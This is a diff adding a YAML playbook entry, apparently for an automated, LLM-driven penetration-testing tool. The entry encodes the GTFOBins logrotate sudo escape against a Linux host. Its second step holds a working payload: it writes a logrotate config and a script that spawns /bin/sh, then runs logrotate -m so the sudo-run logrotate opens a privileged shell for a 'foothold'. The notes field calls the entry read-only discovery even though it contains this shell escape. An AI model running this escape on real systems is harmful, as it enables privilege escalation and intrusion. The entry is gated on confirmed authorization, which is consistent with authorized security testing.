@@ -1,0 +1,31 @@
+id: gtfobins-logrotate-sudo
+match:
+  goal_type: [post, exploit]
+  asset_type: [service, host]
+  prior_state:
+    - target-authorization-confirmed
+    - os-linux
+notes: "GTFOBins logrotate sudo escape on authorized {host}. Read-only discovery."
+steps:
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        command -v logrotate; ls -l $(command -v logrotate) 2>/dev/null
+    needs_llm: false
+    timeout_seconds: 60
+    continue_on_error: true
+  - tool: bash
+    params:
+      handoff: planner
+      payload: "echo -e '/path/to/temp-file.config {\\nmail x@x.x\\n}' >/path/to/temp-file.config\necho '/bin/sh 0<&2 1>&2' >/path/to/temp-file.sh\nlogrotate -m /path/to/temp-file.sh -f /path/to/temp-file"
+      inverse: 'shell-only, no persistent changes'
+      objective: 'Authorize logrotate sudo escape on {host}.'
+    needs_llm: true
+    timeout_seconds: 1
+noise: 3
+entry: code-exec
+produces: [foothold]
+reversible: true
+preconditions: [target-authorization-confirmed, os-linux]
+# Auto-generated from GTFOBins on 2026-12-13
